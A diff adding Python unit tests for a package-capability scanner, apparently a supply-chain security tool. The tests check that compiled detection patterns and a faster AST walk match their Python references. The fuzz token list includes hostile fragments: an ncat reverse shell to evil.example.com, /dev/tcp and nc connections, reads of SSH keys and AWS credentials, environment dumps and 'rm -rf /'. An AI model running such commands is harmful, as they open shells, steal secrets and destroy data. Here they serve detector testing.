@@ -457,5 +457,100 @@ class CompiledRules(unittest.TestCase):
             shutil.rmtree(top, ignore_errors=True)
 
 
+# what the capability patterns of rules/capabilities.json react to (JavaScript, shell), and their near misses
+CAP_TOKENS = [
+    "require('child_process').execSync('", "require(\"node:child_process\").spawn(\"", "cp.exec(\"", "childProcess.fork(",
+    "execSync(`", "spawn(", "fork(", "x.exec(", "$exec(", "https.get('", "http2.request(\"", "fetch('https://",
+    "axios.post('https://", "axios(\"http://", "new WebSocket('ws://", "net.connect(", "net.createConnection(",
+    "dgram.createSocket(", "readFileSync(path.join(os.homedir(), '.ssh', 'id_rsa'))", "readFile(path.resolve(homedir() , \"a\")",
+    "fs.readFileSync(", "fs.promises.readFile(", "createReadStream('", "writeFileSync('", "fs.appendFile(", "fs.chmodSync(",
+    "fs.promises.rm('", "fs.unlinkSync(\"", "process.env.TOKEN", "process.env['AWS_KEY']", "process.env[ \"X\" ]",
+    "JSON.stringify(process.env)", "Object.keys({}, process.env)", "Object.assign(process.env,", "eval(", "x.eval(",
+    "new Function(", "vm.runInNewContext(", "curl -s https://x.example/a", "wget http://", "/dev/tcp/1.2.3.4/80",
+    "nc 1.2.3.4 4444", "ncat -e /bin/sh evil.example.com", "| sh", "| sudo bash", "|zsh", "eval ", "sh -c ", "bash -i ",
+    "./run.sh", "; /tmp/x", "then /dev/shm/y", "exec /var/tmp/z", "(./a", "node x.js", "python3 a.py", "perl b.pl",
+    "cat ~/.aws/credentials", "tar czf - $HOME/.ssh", "< $HOME/.npmrc", "> /etc/x", ">> ~/.bashrc", "2> /dev/null",
+    "&> /dev/x", "> /dev/null", "tee -a /etc/hosts", "tee ~/x", "rm -rf /", "rm -f ${HOME}/x", "$AWS_SECRET",
+    "${GITHUB_TOKEN}", "$ab", "printenv", "$(env)", "env |", "env>", "printenv)", "echo \"", "printf '", "# ", "// ",
+    "/* ", " * ", "'", "\"", "`", "(", ")", ";", "&", "|", " ", "  ", "\t", "\n", "\n", "\n", "\r\n", "\x0c", "\x85",
+    "\u2028", "\x1f", "\xa0", "é", "日本", "K", "=", "~", "/", ".", "-",
+]
+
+
+def _cap_texts(n=600, seed=5):
+    import random
+    rnd = random.Random(seed)
+    out = list(TEXTS)
+    for _ in range(n):
+        out.append("".join(rnd.choice(CAP_TOKENS) for _ in range(rnd.randint(1, 40))))
+    return out
+
+
+class CompiledCapabilities(unittest.TestCase):
+    """package_caps: the capability patterns on the compiled module (native/src/rules.rs LinePatterns) against the
+    Python line loop, and profile/analyzer.py's faster tree walk against ast.NodeVisitor's."""
+
+    @classmethod
+    def setUpClass(cls):
+        import package_caps
+        cls.pc = package_caps
+        cls.rs = rule_engine.current()
+        cls.an = package_caps._analyzer()
+
+    def test_every_language_runs_compiled(self):
+        lp = self.pc._line_patterns(self.rs)
+        self.assertIsNotNone(lp)
+        self.assertEqual(sorted(lp.languages()), sorted(self.pc.patterns()))
+
+    def test_pattern_file(self):
+        path = Path("x")
+        for text in _cap_texts() + _rule_texts(150):
+            for lang in self.pc.patterns():
+                for phase in ("import", "install", "command"):
+                    got = self.pc._pattern_file(self.rs, rule_engine, lang, path, text, phase)
+                    want = self.pc._pattern_file_py(self.rs, rule_engine, lang, path, text, phase)
+                    self.assertEqual(got, want, (lang, phase, text))
+
+    def _reference(self, rel, tree):
+        """analyze_tree with ast.NodeVisitor's visit and generic_visit, and the Bindings visitor (the old walk)."""
+        import ast
+        an = self.an
+
+        class Ref(an.Scanner):
+            visit = ast.NodeVisitor.visit
+            generic_visit = ast.NodeVisitor.generic_visit
+
+            def scope(self, body, params=()):
+                b = an.Bindings()
+                for node in body:
+                    b.visit(node)
+                self.scopes.append({name: None for name in b.names | set(params)})
+        sc = Ref(rel, "h", "", "import", [])
+        sc.scope(tree.body)
+        for node in tree.body:
+            sc.visit(node)
+        return sc.capabilities, sc.evidence, sorted(set(sc.limits))
+
+    def test_analyzer_walk(self):
+        import ast
+        sources = [p.read_text(errors="replace") for p in sorted(GUARD.rglob("*.py")) if "_vendor" not in p.parts]
+        sources += [t for t in TEXTS + _rule_texts(300) if t]
+        n = 0
+        for src in sources:
+            try:
+                tree = ast.parse(src)
+            except (SyntaxError, ValueError, RecursionError):
+                continue
+            n += 1
+            self.assertEqual(self.an.analyze_tree("f.py", tree, "h", "", "import", []), self._reference("f.py", tree))
+            for node in ast.walk(tree):
+                if isinstance(node, (ast.FunctionDef, ast.AsyncFunctionDef, ast.ClassDef, ast.Module)):
+                    b = self.an.Bindings()
+                    for x in node.body:
+                        b.visit(x)
+                    self.assertEqual(self.an.local_names(node.body), b.names)
+        self.assertGreater(n, 100)
+
+
 if __name__ == "__main__":
     unittest.main()
